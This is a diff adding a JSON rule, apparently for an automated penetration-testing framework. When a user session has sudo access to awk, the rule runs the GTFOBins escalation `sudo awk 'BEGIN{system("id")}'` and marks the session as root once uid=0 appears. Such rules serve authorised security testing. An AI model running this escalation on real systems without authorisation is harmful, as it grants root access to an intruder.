@@ -1,0 +1,55 @@
+{
+  "id": "DD-ESC-SUDO-AWK-001",
+  "name": "sudo awk yields a root identity",
+  "phase": "escalate",
+  "severity": "high",
+  "tags": [
+    "privesc",
+    "sudo",
+    "gtfobins",
+    "awk"
+  ],
+  "oracle": "stdout contains uid=0(root) after the sudo payload",
+  "references": [
+    "https://gtfobins.github.io/gtfobins/awk/"
+  ],
+  "when": {
+    "all": [
+      {
+        "fact": "session.privilege",
+        "op": "eq",
+        "value": "user"
+      },
+      {
+        "fact": "host.sudo",
+        "op": "contains",
+        "value": "/usr/bin/awk"
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-privesc",
+      "kind": "privesc",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "sudo awk 'BEGIN{system(\"id\")}'",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "root",
+      "from": "stdout",
+      "regex": "uid=0\\(root\\)"
+    }
+  ],
+  "emit": {
+    "session": {
+      "privilege": "root"
+    }
+  },
+  "node": "privesc"
+}
